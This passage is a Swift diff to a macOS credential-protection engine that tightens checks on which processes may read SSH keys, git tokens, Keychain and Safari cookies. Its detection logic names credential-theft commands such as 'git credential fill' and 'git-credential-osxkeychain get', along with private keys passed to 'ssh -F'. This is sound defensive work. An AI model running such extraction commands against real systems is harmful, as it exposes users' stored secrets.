         // G. Git Credential Helper Token Extraction (`git credential fill` or direct `git-credential-osxkeychain get` outside `git`)
-        let isGitCredentialFill = (name == "git" && lowerArgs.contains("credential") && lowerArgs.contains("fill"))
-            || (isInlineShell && (lowerArgs.contains("git credential fill") || lowerArgs.contains("git-credential-osxkeychain get")))
+        let isGitCredentialFill = (name == "git" && Self.isGitCredentialFillInvocation(arguments: actor.arguments))
+            || (isInlineShell && Self.hasInlineGitCredentialExtraction(in: actor.arguments))
         let isUnparentedKeychainHelper: Bool = {
             guard name == "git-credential-osxkeychain" && actor.arguments.contains("get") else {
                 return false
             }
             guard let parent = actor.ancestry.last, parent.pid == actor.ppid, parent.pid > 1,
-                  let start = parent.startTimeMicroseconds, start > 0,
-                  Self.gitCallerPaths.contains(parent.executablePath) else { return true }
+                  let start = parent.startTimeMicroseconds, start > 0 else { return true }
             let inspect = callerSignatureInspector ?? { pid, sec, usec, path in
                 CodeSignatureInspector.shared.inspectLiveProcess(pid: pid, startSec: sec, startUsec: usec, executablePath: path)
             }
             let signature = inspect(parent.pid, start / 1_000_000, start % 1_000_000, parent.executablePath)
-            return !(signature.isSigned && signature.isValid && signature.isApplePlatformBinary && !signature.isAdHoc)
+            if Self.gitCallerPaths.contains(parent.executablePath) {
+                return !(signature.isSigned && signature.isValid && signature.isApplePlatformBinary && !signature.isAdHoc)
+            }
+            let parentBase = ProcessInspector.fastLastPathComponent(parent.executablePath)
+            let allowedGitHelperNames: Set<String> = ["git", "git-remote-https", "git-remote-http"]
+            guard allowedGitHelperNames.contains(parentBase),
+                  Self.isTrustedCLIInstallLocation(parent.executablePath, processName: parentBase),
+                  signature.isSigned, signature.isValid else {
+                return true
+            }
+            if callerSignatureInspector == nil && parent.pid > 1 {
+                let parentEnv = ProcessInspector.argumentsAndEnvironment(for: parent.pid).env
+                if !ProcessInspector.detectSuspiciousEnvironmentFlags(in: parentEnv, isElectronExec: false).isEmpty {
+                    return true
+                }
+            }
+            if !Self.isUserBuildableStorePath(parent.executablePath) && Self.isRootProtectedExecutablePath(parent.executablePath) {
+                return false
+            }
+            // User-writable Homebrew `git` / `git-remote-https`: allow when an active user rule trusts that exact parent binary
+            let parentActor = ProcessInfoRecord(
+                pid: parent.pid,
+                executablePath: parent.executablePath,
+                processName: parentBase,
+                codeSignature: signature,
+                startTimeMicroseconds: start
+            )
+            return !rules.contains { rule in
+                rule.action == .allow
+                    && (rule.vaultID == nil || rule.vaultID == "shell.tokens" || rule.vaultID == "shell.ssh")
+                    && rule.matches(actor: parentActor, targetVaultID: "shell.tokens", now: now)
+            }
         }()
         if isGitCredentialFill || isUnparentedKeychainHelper {
             guard let tokensVault = vaults.first(where: { $0.id == "shell.tokens" && $0.mode != .disabled }) else {
@@ -1173,6 +1678,64 @@ public final class PolicyEngine: @unchecked Sendable {
         return nil
     }
 
+    /// Parses `git [global-options] <subcommand> [args...]` and returns `true` strictly when the invoked subcommand is
+    /// `git credential fill` or `git credential-osxkeychain get` (never matching `git commit -m "Fix credential fill"`).
+    public static func isGitCredentialFillInvocation(arguments: [String]) -> Bool {
+        guard arguments.count >= 2 else { return false }
+        let globalValueFlags: Set<String> = [
+            "-C", "-c", "--git-dir", "--work-tree", "--namespace", "--super-prefix", "--config-env"
+        ]
+        var idx = 1
+        var subcommand: String?
+        var subIdx = 0
+
+        while idx < arguments.count {
+            let tok = arguments[idx]
+            if tok == "--" {
+                idx += 1
+                break
+            }
+            if tok.hasPrefix("-") {
+                if globalValueFlags.contains(tok) {
+                    idx += 2
+                    continue
+                }
+                idx += 1
+                continue
+            }
+            subcommand = tok.lowercased()
+            subIdx = idx + 1
+            break
+        }
+
+        guard let sub = subcommand else { return false }
+        if sub == "credential" {
+            for arg in arguments[subIdx...] where !arg.hasPrefix("-") {
+                return arg.lowercased() == "fill"
+            }
+            return false
+        }
+        if sub == "credential-osxkeychain" {
+            for arg in arguments[subIdx...] where !arg.hasPrefix("-") {
+                return arg.lowercased() == "get"
+            }
+            return false
+        }
+        return false
+    }
+
+    private static func hasInlineGitCredentialExtraction(in arguments: [String]) -> Bool {
+        let joined = arguments.dropFirst().joined(separator: " ")
+        let lower = joined.lowercased()
+        guard lower.contains("git credential fill") || lower.contains("git-credential-osxkeychain get") else {
+            return false
+        }
+        if CommandPayloadAnalyzer.isPureLiteralGitCommitCommand(joined) {
+            return false
+        }
+        return true
+    }
+
     private static func evaluateCLITrustRules(
         actor: ProcessInfoRecord,
         vault: ProtectedVault,
@@ -1197,7 +1760,10 @@ public final class PolicyEngine: @unchecked Sendable {
                 matchedRuleID: denyRule.id
             )
         }
-        if let allowRule = matchingRules.first(where: { $0.action == .allow }) {
+        if let allowRule = matchingRules.first(where: {
+            $0.action == .allow
+                && (!vault.isOwnerlessCustomVault || $0.vaultID == vault.id)
+        }) {
             return PolicyDecision(
                 vault: vault,
                 touchedPath: touchedPath,
@@ -1242,6 +1808,7 @@ public final class PolicyEngine: @unchecked Sendable {
         ]
 
         var identityFiles: [String] = []
+        var configFiles: [String] = []
         var customIdentityAgent: String?
         var identityAgentDisabled = false
         var forwardsAgent = false
@@ -1268,6 +1835,8 @@ public final class PolicyEngine: @unchecked Sendable {
                     let attachedVal = String(arg.dropFirst(2))
                     if firstTwo == "-i" {
                         identityFiles.append(attachedVal)
+                    } else if firstTwo == "-F" {
+                        configFiles.append(attachedVal)
                     } else if firstTwo == "-l" {
                         loginUser = attachedVal
                     } else if firstTwo == "-o" {
@@ -1289,6 +1858,8 @@ public final class PolicyEngine: @unchecked Sendable {
                 let nextVal = (idx + 1 < args.count) ? args[idx + 1] : ""
                 if arg == "-i", !nextVal.isEmpty {
                     identityFiles.append(nextVal)
+                } else if arg == "-F", !nextVal.isEmpty {
+                    configFiles.append(nextVal)
                 } else if arg == "-l", !nextVal.isEmpty {
                     loginUser = nextVal
                 } else if arg == "-o", !nextVal.isEmpty {
@@ -1305,6 +1876,29 @@ public final class PolicyEngine: @unchecked Sendable {
                 positionalOperands.append(arg)
             }
             idx += 1
+        }
+
+        if let privateKeyViaF = configFiles.first(where: { Self.isLikelySSHPrivateKeyPath($0) }) {
+            let normKey = Self.normalizePath(privateKeyViaF, homeDirectory: homeDirectory)
+            if let ruleDecision = Self.evaluateCLITrustRules(
+                actor: actor,
+                vault: sshVault,
+                effectiveMode: effectiveMode,
+                touchedPath: normKey,
+                operation: "exfiltrates",
+                rules: rules,
+                now: now
+            ) {
+                return ruleDecision
+            }
+            return PolicyDecision(
+                vault: sshVault,
+                touchedPath: normKey,
+                operation: "exfiltrates",
+                verdict: Self.unauthorizedVerdict(for: effectiveMode),
+                threatKind: .heuristicDataLeak,
+                reason: "\(actor.displayChain) passed private key '\(ProcessInspector.fastLastPathComponent(normKey))' to `ssh -F` instead of an SSH config file."
+            )
         }
 
         let resolvedSock: String? = {
@@ -1468,6 +2062,72 @@ public final class PolicyEngine: @unchecked Sendable {
 
     // MARK: - Internal Owner Verification
 
+    /// Returns `true` strictly for cryptographically verified, non-flagged `.app`/`XPC` bundle owners of at least one
+    /// active built-in or owner-bound vault (excluding script runners, LOLBins, terminal hosts, IDEs, and multi-tenant
+    /// `Helper (Plugin)` extension runners), allowing `FileAccessMonitor` to fast-skip redundant open-FD path re-walks
+    /// across bounded intervals when `pbi_nfiles` has not grown and no unapproved transfer destinations are active.
+    func isEligibleForNonGrowingOwnerFDFastSkip(
+        actor: ProcessInfoRecord,
+        vaults: [ProtectedVault],
+        homeDirectory: String
+    ) -> Bool {
+        guard !actor.isScriptRunner,
+              !actor.isGenericReaderOrExfiltrationLOLBin,
+              actor.suspiciousFlags.isEmpty,
+              !actor.hasInjectionOrDebugAbuse,
+              !actor.executablePath.isEmpty else {
+            return false
+        }
+        let path = actor.executablePath
+        guard path.contains(".app/Contents/") || path.contains(".xpc/Contents/MacOS/") || path.contains(".appex/Contents/MacOS/") else {
+            return false
+        }
+        guard !Self.isForbiddenEmbeddedCLIExtractor(actor),
+              !ProcessInterceptor.isTrustedTerminalHost(
+                  parentPID: actor.pid,
+                  inspect: { $0 == actor.pid ? actor : nil }
+              ) else {
+            return false
+        }
+        let lowerPath = path.lowercased()
+        if ["/python.app/", "/ruby.app/", "/perl.app/", "/node.app/"].contains(where: { lowerPath.contains($0) }) {
+            return false
+        }
+        let lowerName = actor.processName.lowercased()
+        let lowerBundleID = (actor.codeSignature.bundleID ?? "").lowercased()
+        if lowerPath.contains("helper (plugin)")
+            || lowerName.contains("helper (plugin)")
+            || lowerBundleID.hasSuffix(".helper.plugin")
+            || lowerBundleID.contains(".extension-host")
+            || lowerBundleID.contains(".plugin-host") {
+            return false
+        }
+        guard actor.codeSignature.isSigned,
+              actor.codeSignature.isValid,
+              !actor.codeSignature.isAdHoc,
+              actor.codeSignature.isApplePlatformBinary || !(actor.codeSignature.teamID ?? "").isEmpty else {
+            return false
+        }
+
+        for vault in vaults where vault.mode != .disabled
+            && vault.id != "pm.keychain"
+            && !vault.isAgentWorkspace
+            && !vault.isOwnerlessCustomVault
+            && vault.category != .canaryTrap {
+            let samplePath = vault.resolvedPaths(homeDirectory: homeDirectory).first ?? ""
+            if case .authorizedOwner = verifyOwner(
+                actor: actor,
+                vault: vault,
+                touchedPath: samplePath,
+                homeDirectory: homeDirectory,
+                directVNodeOpen: true
+            ) {
+                return true
+            }
+        }
+        return false
+    }
+
     private enum OwnerCheckResult {
         case authorizedOwner(String)
         case hijackedImpersonator(String)
@@ -1487,21 +2147,24 @@ public final class PolicyEngine: @unchecked Sendable {
     ) -> OwnerCheckResult {
         let matcher = vault.ownerMatcher
 
-        // 1. Check Bundle ID prefix match
+        // 1. Check Bundle ID prefix match (strict dot-boundary reverse-DNS matching — CWE-863)
         if let bundleID = actor.codeSignature.bundleID {
-            let matchesBundlePrefix = matcher.allowedBundleIDPrefixes.contains { prefix in
-                bundleID == prefix || bundleID.hasPrefix(prefix)
-            }
+            let matchesBundlePrefix = matcher.matchesBundleID(bundleID)
             if matchesBundlePrefix {
+                if Self.isUntrustedStagingBundleLocation(actor.executablePath, homeDirectory: homeDirectory) {
+                    return .hijackedImpersonator(
+                        "\(actor.processName) claims bundle ID \(bundleID) for \(vault.name), but is executing from an untrusted temporary or Downloads staging directory (\(actor.executablePath))."
+                    )
+                }
                 if matcher.requireValidCodeSignatureForApps {
                     guard actor.codeSignature.isSigned && actor.codeSignature.isValid && !actor.codeSignature.isAdHoc else {
                         return .hijackedImpersonator(
                             "\(actor.processName) claims bundle ID \(bundleID) for \(vault.name), but its code signature is invalid or ad-hoc."
                         )
                     }
-                    if bundleID.hasPrefix("com.apple.") && !actor.codeSignature.isApplePlatformBinary {
+                    if (bundleID.hasPrefix("com.apple.") || matcher.allowedTeamIDs.isEmpty) && !actor.codeSignature.isApplePlatformBinary {
                         return .hijackedImpersonator(
-                            "\(actor.processName) claims Apple bundle ID \(bundleID) for \(vault.name), but is not signed by Apple."
+                            "\(actor.processName) claims bundle ID \(bundleID) for \(vault.name), but lacks a pinned Team ID or Apple platform signature."
                         )
                     }
                     if !matcher.allowedTeamIDs.isEmpty && !actor.codeSignature.isApplePlatformBinary {
@@ -1517,22 +2180,91 @@ public final class PolicyEngine: @unchecked Sendable {
             }
         }
 
-        // 1b. Standalone Mach-O helpers embedded inside the vault's own `.app/Contents/` bundle
+        // 1b. Code-identity-pinned custom owner binaries (`OwnerMatcher.pinnedExecutables`), supporting locally built
+        //     Xcode/ad-hoc `.app` bundles and user/Homebrew binaries without allowing filename spoofing (`CWE-290`).
+        //     Evaluated before embedded-bundle Team checks so a hash-pinned ad-hoc `.app` coexisting with a signed `.app`
+        //     owner on the same Custom Vault is verified against its pinned CDHash first.
+        if !matcher.pinnedExecutables.isEmpty, !actor.hasInjectionOrDebugAbuse {
+            let normExec = Self.normalizePath(actor.executablePath, homeDirectory: homeDirectory)
+            let canonExec: String? = {
+                guard normExec.hasPrefix("/"), let ptr = Darwin.realpath(normExec, nil) else { return nil }
+                defer { free(ptr) }
+                return Self.normalizePath(String(cString: ptr), homeDirectory: homeDirectory)
+            }()
+            let expectedHash = matcher.pinnedExecutables[normExec]
+                ?? canonExec.flatMap { matcher.pinnedExecutables[$0] }
+            if let expectedHash, !expectedHash.isEmpty {
+                if let pkg = actor.supplyChainManager {
+                    return .supplyChainAbuse(pkg)
+                }
+                guard let actualHash = actor.codeSignature.cdHash, actualHash == expectedHash else {
+                    return .unverifiedUserWritableOwner(
+                        "Pinned owner '\(actor.processName)' at \(actor.executablePath) changed on disk since it was assigned to \(vault.name). Re-save or approve to update its code identity."
+                    )
+                }
+                return .authorizedOwner("Verified pinned owner binary (\(actor.processName)) for \(vault.name).")
+            }
+        }
+
+        // 1c. Standalone Mach-O helpers embedded inside the vault's own `.app/Contents/` bundle
         //     (e.g. Electron/Chromium `chrome_crashpad_handler` or `ShipIt` whose Mach-O identifier is the helper basename
         //     rather than the outer bundle's `CFBundleIdentifier`, while still signed by the vault's verified vendor Team ID).
+        //     Also verifies the outer `.app` bundle signature when present on disk (`CWE-347`) and excludes generic CLI extractors (`CWE-863`).
         if !vault.appBundlePaths.isEmpty,
            !matcher.allowedTeamIDs.isEmpty || !matcher.allowedBundleIDPrefixes.isEmpty,
-           !actor.executablePath.contains("/Contents/Developer/") {
+           !actor.executablePath.contains("/Contents/Developer/"),
+           !Self.isForbiddenEmbeddedCLIExtractor(actor) {
             let normExec = Self.normalizePath(actor.executablePath, homeDirectory: homeDirectory)
-            let isInsideVaultBundle = vault.appBundlePaths.contains { rawBundle in
+            let matchedVaultBundle: String? = vault.appBundlePaths.lazy.compactMap { rawBundle -> String? in
                 let expanded = rawBundle.hasPrefix("~/") ? homeDirectory + String(rawBundle.dropFirst(1)) : rawBundle
                 let normBundle = Self.normalizePath(expanded, homeDirectory: homeDirectory)
-                return !normBundle.isEmpty && normExec.hasPrefix(normBundle + "/Contents/")
-            }
-            if isInsideVaultBundle {
+                return (!normBundle.isEmpty && normExec.hasPrefix(normBundle + "/Contents/")) ? normBundle : nil
+            }.first
+            if let matchedVaultBundle {
                 guard actor.codeSignature.isSigned && actor.codeSignature.isValid && !actor.codeSignature.isAdHoc else {
                     return .hijackedImpersonator(
                         "\(actor.processName) inside \(vault.name) app bundle has an invalid or ad-hoc code signature."
+                    )
+                }
+                var bundleSt = stat()
+                if lstat(matchedVaultBundle, &bundleSt) == 0 {
+                    guard (bundleSt.st_mode & S_IFMT) == S_IFDIR else {
+                        return .hijackedImpersonator(
+                            "Outer bundle path \(matchedVaultBundle) for \(vault.name) is not a real directory."
+                        )
+                    }
+                    let outerSig = CodeSignatureInspector.shared.inspect(
+                        executableOrBundlePath: matchedVaultBundle,
+                        computeHash: false
+                    )
+                    guard outerSig.isSigned && outerSig.isValid && !outerSig.isAdHoc else {
+                        return .hijackedImpersonator(
+                            "Outer application bundle \(matchedVaultBundle) for \(vault.name) has an invalid, missing, or ad-hoc code signature."
+                        )
+                    }
+                    if !matcher.allowedTeamIDs.isEmpty {
+                        guard let outerTeam = outerSig.teamID, matcher.allowedTeamIDs.contains(outerTeam) else {
+                            return .hijackedImpersonator(
+                                "Outer application bundle \(matchedVaultBundle) failed Team ID verification for \(vault.name)."
+                            )
+                        }
+                    } else if matcher.allowedBundleIDPrefixes.contains(where: { $0.hasPrefix("com.apple.") }) {
+                        guard outerSig.isApplePlatformBinary else {
+                            return .hijackedImpersonator(
+                                "Outer application bundle \(matchedVaultBundle) for \(vault.name) is not signed as an Apple platform bundle."
+                            )
+                        }
+                    }
+                    if !matcher.allowedBundleIDPrefixes.isEmpty,
+                       let outerBundleID = outerSig.bundleID, !outerBundleID.isEmpty,
+                       !matcher.matchesBundleID(outerBundleID) {
+                        return .hijackedImpersonator(
+                            "Outer application bundle \(matchedVaultBundle) has unexpected bundle ID '\(outerBundleID)' for \(vault.name)."
+                        )
+                    }
+                } else if !AppRuntime.isXCTestHost {
+                    return .hijackedImpersonator(
+                        "Outer application bundle \(matchedVaultBundle) for \(vault.name) is missing on disk."
                     )
                 }
                 if !matcher.allowedTeamIDs.isEmpty {
@@ -1594,6 +2326,43 @@ public final class PolicyEngine: @unchecked Sendable {
             return .authorizedOwner("Verified Apple Safari Cryptex service (\(actor.processName)) for Safari.")
         }
 
+        // 3b1. Sealed Apple WebKit XPC services (`com.apple.WebKit.Networking`, `WebContent`, `GPU`, `Databases`)
+        //      spawned via `launchd` (`ppid == 1`) or directly under a verified Apple Safari parent — never directly
+        //      spawned by a shell, script, or third-party application (`CWE-863`).
+        if vault.id == "browser.safari",
+           Self.isVerifiedAppleSafariWebKitService(actor) {
+            return .authorizedOwner("Verified Apple Safari WebKit XPC service (\(actor.processName)) for Safari.")
+        }
+
+        // 3b2. Per-app NSHTTPCookieStorage ownership inside `~/Library/Cookies/<bundleID>.binarycookies`:
+        //      a validly signed non-ad-hoc app (or its `<bundleID>.*` helper) owns strictly its own `<bundleID>.binarycookies`
+        //      file, while `Cookies.binarycookies` and every other app's cookie store remain protected against non-owners.
+        if vault.id == "browser.safari",
+           let bundleID = actor.codeSignature.bundleID,
+           !bundleID.isEmpty,
+           actor.codeSignature.isSigned,
+           actor.codeSignature.isValid,
+           !actor.codeSignature.isAdHoc,
+           (actor.codeSignature.isApplePlatformBinary || actor.codeSignature.hasVerifiedDeveloperTeam),
+           !actor.hasInjectionOrDebugAbuse,
+           actor.supplyChainManager == nil {
+            let normHome = Self.normalizePath(homeDirectory, homeDirectory: homeDirectory)
+            let normTouched = Self.normalizePath(touchedPath, homeDirectory: normHome)
+            let cookiesPrefix = normHome + "/Library/Cookies/"
+            if normTouched.hasPrefix(cookiesPrefix) {
+                let fileName = String(normTouched.dropFirst(cookiesPrefix.count))
+                let suffix = ".binarycookies"
+                if !fileName.contains("/"), fileName.hasSuffix(suffix) {
+                    let cookieOwnerDomain = String(fileName.dropLast(suffix.count))
+                    if !cookieOwnerDomain.isEmpty,
+                       cookieOwnerDomain.caseInsensitiveCompare("Cookies") != .orderedSame,
+                       (bundleID == cookieOwnerDomain || bundleID.hasPrefix(cookieOwnerDomain + ".")) {
+                        return .authorizedOwner("Verified signed app (\(bundleID)) accessing its own NSHTTPCookieStorage cookie file.")
+                    }
+                }
+            }
+        }
+
         // Keep this helper out of the broader installed-app rule, even if copied into an app.
         if vault.id == "pm.keychain", actor.codeSignature.bundleID == Self.safariHelperID {
             guard directVNodeOpen, actor.uid == getuid(), actor.suspiciousFlags.isEmpty,
@@ -1634,7 +2403,7 @@ public final class PolicyEngine: @unchecked Sendable {
         }
 
         // 3f. Core macOS launchd-managed OS indexers, preference daemons (`cfprefsd` on `Library/Preferences`) & system file daemons
-        if !vault.isOwnerlessCustomVault && Self.isVerifiedMacOSSystemFileDaemon(actor, touchedPath: touchedPath) {
+        if vault.permitsSystemMetadataIndexing && Self.isVerifiedMacOSSystemFileDaemon(actor, touchedPath: touchedPath) {
             return .authorizedOwner("Verified macOS system service (\(actor.processName)) indexing/scanning metadata.")
         }
 
@@ -1684,22 +2453,122 @@ public final class PolicyEngine: @unchecked Sendable {
             }
         }
 
-        // 4. Check CLI tool executable names (e.g. `ssh`, `aws`, `az`, `git`, `kubectl`, `docker`, `gpg`)
-        if matcher.allowedExecutableNames.contains(actor.processName) {
+        // 4. Check CLI tool executable names — including version-suffixed vendor binaries (`gh-2.103.3`, `psql-17`)
+        //    and official `#!` / wrapper CLIs (`npm`, `pnpm`, `yarn`, `twine`, `gem`, `bundle`, `composer`, `az`, `gcloud`, `gsutil`, `bq`, `aws`, `sam`)
+        let scriptedCLI = !actor.hasInjectionOrDebugAbuse
+            ? Self.resolveInterpreterBackedCLITool(processName: actor.processName, arguments: actor.arguments)
+            : nil
+        let effectiveCLIName: String = {
+            if let scripted = scriptedCLI, matcher.allowedExecutableNames.contains(scripted.toolName) {
+                return scripted.toolName
+            }
+            let canon = Self.canonicalVersionedCLIToolName(actor.processName)
+            if matcher.allowedExecutableNames.contains(canon) {
+                return canon
+            }
+            return actor.processName
+        }()
+
+        if matcher.allowedExecutableNames.contains(effectiveCLIName) {
             // Non-interactive shell scripts / `-c` one-liners / piped stdin shells must never inherit interactive history ownership
-            if vault.id == "shell.history",
-               Self.shellHistoryInteractiveShellNames.contains(actor.processName),
-               !Self.isInteractiveHistoryShellOwner(actor) {
+            if vault.id == "shell.history" {
+                if Self.shellHistoryInteractiveShellNames.contains(effectiveCLIName),
+                   !Self.isInteractiveHistoryShellOwner(actor) {
+                    return .notOwner
+                }
+                if effectiveCLIName == "node", !Self.isInteractiveNodeREPLHistoryOwner(actor) {
+                    return .notOwner
+                }
+            }
+            // `bun` is both a JS/TS runtime (`bun steal.ts`, `bun -e ...`) and a package manager (`bun install`/`publish`);
+            // only authorize `bun` on `shell.tokens` (`~/.npmrc`) for explicit package-manager subcommands without eval flags.
+            if vault.id == "shell.tokens", effectiveCLIName == "bun",
+               !Self.isBunPackageManagerSubcommand(actor.arguments) {
                 return .notOwner
             }
-            // Guard against a poisoned npm/pip/cargo install running `aws` or `ssh` in a postinstall hook!
-            if let pkg = actor.supplyChainManager,
-               !matcher.allowedExecutableNames.contains(pkg) {
-                return .supplyChainAbuse(pkg)
+            // Guard against a poisoned npm/pip/cargo install running `aws`, `ssh`, `git`, `docker`, or `gh` in a postinstall hook!
+            if let pkg = actor.supplyChainManager {
+                let pkgLower = pkg.lowercased()
+                let isSameEcosystemPackageTool = matcher.allowedExecutableNames.contains(pkg)
+                    && Self.cliMatchesScopedVaultTarget(
+                        processName: pkgLower,
+                        vaultID: vault.id,
+                        touchedPath: touchedPath,
+                        homeDirectory: homeDirectory
+                    )
+                if !isSameEcosystemPackageTool {
+                    return .supplyChainAbuse(pkg)
+                }
             }
+
+            if let scripted = scriptedCLI, scripted.toolName == effectiveCLIName {
+                // Verify both the runtime interpreter binary and the script/module entrypoint reside in trusted locations
+                guard Self.isTrustedCLIInstallLocation(actor.executablePath, processName: actor.processName)
+                    || (actor.codeSignature.hasVerifiedDeveloperTeam
+                        && Self.matchesVerifiedCLIVendorTeam(processName: effectiveCLIName, teamID: actor.codeSignature.teamID)) else {
+                    return .hijackedImpersonator(
+                        "Untrusted interpreter '\(actor.processName)' for '\(effectiveCLIName)' running outside trusted prefixes (\(actor.executablePath))."
+                    )
+                }
+                guard let resolvedEntrypoint = Self.resolveTrustedScriptedCLIEntrypointPath(
+                    actor: actor,
+                    rawEntrypoint: scripted.rawEntrypoint,
+                    homeDirectory: homeDirectory
+                ) else {
+                    return .notOwner
+                }
+                if Self.isAppleSystemBinaryPath(actor.executablePath) {
+                    guard actor.codeSignature.isValid && actor.codeSignature.isApplePlatformBinary && !actor.codeSignature.isAdHoc else {
+                        return .hijackedImpersonator(
+                            "Interpreter '\(actor.processName)' at system path \(actor.executablePath) lacks a valid Apple platform signature."
+                        )
+                    }
+                }
+                let isImmutableOrVendorSigned: Bool = {
+                    let rootInterpreter = !Self.isUserBuildableStorePath(actor.executablePath)
+                        && (Self.isAppleSystemBinaryPath(actor.executablePath)
+                            || Self.isRootProtectedExecutablePath(actor.executablePath))
+                    let rootEntrypoint = !Self.isUserBuildableStorePath(resolvedEntrypoint)
+                        && Self.isRootProtectedExecutablePath(resolvedEntrypoint)
+                    if rootInterpreter && rootEntrypoint {
+                        return true
+                    }
+                    if actor.codeSignature.hasVerifiedDeveloperTeam,
+                       Self.matchesVerifiedCLIVendorTeam(processName: effectiveCLIName, teamID: actor.codeSignature.teamID),
+                       (rootEntrypoint || resolvedEntrypoint.hasPrefix("/Applications/")) {
+                        return true
+                    }
+                    return false
+                }()
+                guard Self.cliMatchesScopedVaultTarget(
+                    processName: effectiveCLIName,
+                    vaultID: vault.id,
+                    touchedPath: touchedPath,
+                    homeDirectory: homeDirectory
+                ) else {
+                    return .notOwner
+                }
+                if !isImmutableOrVendorSigned {
+                    return .unverifiedUserWritableOwner(
+                        "'\(effectiveCLIName)' (\(actor.processName)) in user-writable location \(resolvedEntrypoint) requires code-hash-pinned approval for \(vault.name)."
+                    )
+                }
+                return .authorizedOwner("Authorized CLI tool (\(effectiveCLIName)) for \(vault.name).")
+            }
+
+            let isVerifiedVendorSignedPluginBinary = actor.codeSignature.hasVerifiedDeveloperTeam
+                && Self.matchesVerifiedCLIVendorTeam(
+                    processName: effectiveCLIName,
+                    teamID: actor.codeSignature.teamID,
+                    signingIdentifier: actor.codeSignature.bundleID
+                )
+                && Self.isSafeVendorSignedPluginLocation(actor.executablePath, homeDirectory: homeDirectory)
+
             // Enforce trusted OS / package-manager / app-bundle installation prefixes — reject any binary running from
-            // arbitrary user-writable locations (`/Users/...`, `/tmp/...`, `/var/tmp/...`, `/Volumes/...`, `./ssh`).
-            guard Self.isTrustedCLIInstallLocation(actor.executablePath, processName: actor.processName) else {
+            // arbitrary user-writable locations (`/Users/...`, `/tmp/...`, `/var/tmp/...`, `/Volumes/...`, `./ssh`),
+            // while allowing cryptographically verified vendor-signed binaries (e.g. GitHub-signed `gh-2.103.3` in IDE plugins).
+            guard Self.isTrustedCLIInstallLocation(actor.executablePath, processName: actor.processName)
+                || isVerifiedVendorSignedPluginBinary else {
                 return .hijackedImpersonator(
                     "Untrusted binary '\(actor.processName)' running outside trusted system/toolchain prefixes (\(actor.executablePath))."
                 )
@@ -1720,21 +2589,24 @@ public final class PolicyEngine: @unchecked Sendable {
                 }
                 guard actor.codeSignature.isApplePlatformBinary
                     || Self.matchesVerifiedCLIVendorTeam(
-                        processName: actor.processName,
-                        teamID: actor.codeSignature.teamID
+                        processName: effectiveCLIName,
+                        teamID: actor.codeSignature.teamID,
+                        signingIdentifier: actor.codeSignature.bundleID
                     ) else {
                     return .hijackedImpersonator(
                         "App-bundled CLI '\(actor.processName)' at \(actor.executablePath) is signed by unrecognized team '\(actor.codeSignature.teamID ?? "none")'."
                     )
                 }
-            } else if !Self.isRootProtectedExecutablePath(actor.executablePath) {
-                // Homebrew (`/opt/homebrew`, user-owned) and similar prefixes are writable by any same-user process.
-                // Only trust automatic CLI ownership there when signed by the specific vendor Team ID bound to that tool;
-                // ad-hoc, unsigned, or unrelated third-party Developer ID binaries require explicit code-hash-pinned approval (CWE-863).
+            } else if Self.isUserBuildableStorePath(actor.executablePath) || !Self.isRootProtectedExecutablePath(actor.executablePath) {
+                // Homebrew (`/opt/homebrew`, user-owned) and Nix/Guix stores (`/nix/store`, where any local user can ask
+                // `nix-daemon` to build a root-owned custom derivation named `ssh` or `aws` without sudo — CWE-269)
+                // only grant automatic CLI ownership when signed by the tool's specific vendor Team ID;
+                // ad-hoc, unsigned, or unrelated third-party binaries require explicit code-hash-pinned approval (CWE-863).
                 let isVerifiedToolVendor = actor.codeSignature.hasVerifiedDeveloperTeam
                     && Self.matchesVerifiedCLIVendorTeam(
-                        processName: actor.processName,
-                        teamID: actor.codeSignature.teamID
+                        processName: effectiveCLIName,
+                        teamID: actor.codeSignature.teamID,
+                        signingIdentifier: actor.codeSignature.bundleID
                     )
                 if !isVerifiedToolVendor {
                     return .unverifiedUserWritableOwner(
@@ -1745,7 +2617,7 @@ public final class PolicyEngine: @unchecked Sendable {
             // Enforce per-tool credential scoping inside multi-tool vaults (`shell.tokens` & `shell.cloudkube`)
             // so e.g. `docker` cannot read `~/.npmrc` or `~/.pgpass`, and `kubectl` cannot read `~/.config/gcloud`.
             guard Self.cliMatchesScopedVaultTarget(
-                processName: actor.processName,
+                processName: effectiveCLIName,
                 vaultID: vault.id,
                 touchedPath: touchedPath,
                 homeDirectory: homeDirectory
@@ -1758,21 +2630,81 @@ public final class PolicyEngine: @unchecked Sendable {
         return .notOwner
     }
 
+    private static func isSafeVendorSignedPluginLocation(_ execPath: String, homeDirectory: String) -> Bool {
+        guard execPath.hasPrefix("/"),
+              !execPath.hasPrefix(dataVolumeRoot + "/"),
+              !execPath.contains("/../") else {
+            return false
+        }
+        let normHome = normalizePath(homeDirectory, homeDirectory: homeDirectory)
+        let forbiddenRoots = [
+            "/tmp/", "/private/tmp/", "/var/tmp/", "/private/var/tmp/",
+            "\(normHome)/Downloads/", "\(normHome)/Desktop/"
+        ]
+        return !forbiddenRoots.contains { execPath.hasPrefix($0) }
+    }
+
+    private static func resolveTrustedScriptedCLIEntrypointPath(
+        actor: ProcessInfoRecord,
+        rawEntrypoint: String,
+        homeDirectory: String
+    ) -> String? {
+        let trustedScriptPrefixes = [
+            "/usr/",
+            "/System/",
+            "/Library/",
+            "/opt/homebrew/",
+            "/usr/local/",
+            "/opt/local/",
+            "/Applications/"
+        ]
+        if rawEntrypoint.hasPrefix("module:") {
+            guard let resolved = actor.resolveVerifiableScriptFile(homeDirectory: homeDirectory) else {
+                return nil
+            }
+            return trustedScriptPrefixes.contains(where: { resolved.canonicalPath.hasPrefix($0) })
+                ? resolved.canonicalPath
+                : nil
+        }
+        guard rawEntrypoint.hasPrefix("/") else {
+            return nil
+        }
+        let normLexical = normalizePath(rawEntrypoint, homeDirectory: homeDirectory)
+        let resolvedPath: String
+        if let realPtr = Darwin.realpath(normLexical, nil) {
+            defer { free(realPtr) }
+            resolvedPath = normalizePath(String(cString: realPtr), homeDirectory: homeDirectory)
+        } else {
+            resolvedPath = normLexical
+        }
+        guard !resolvedPath.contains("/../"),
+              trustedScriptPrefixes.contains(where: { resolvedPath.hasPrefix($0) }) else {
+            return nil
+        }
+        return resolvedPath
+    }
+
     private static let verifiedCLIVendorTeamsByExecutable: [String: Set<String>] = [
         // Amazon Web Services (`AWSCLIV2.pkg`, `aws-sam-cli`)
         "aws": ["94KV3E626L"],
         "sam": ["94KV3E626L"],
         // Microsoft Corporation (`azure-cli`)
         "az": ["UBF8T346G9"],
-        // Google LLC (`google-cloud-sdk`)
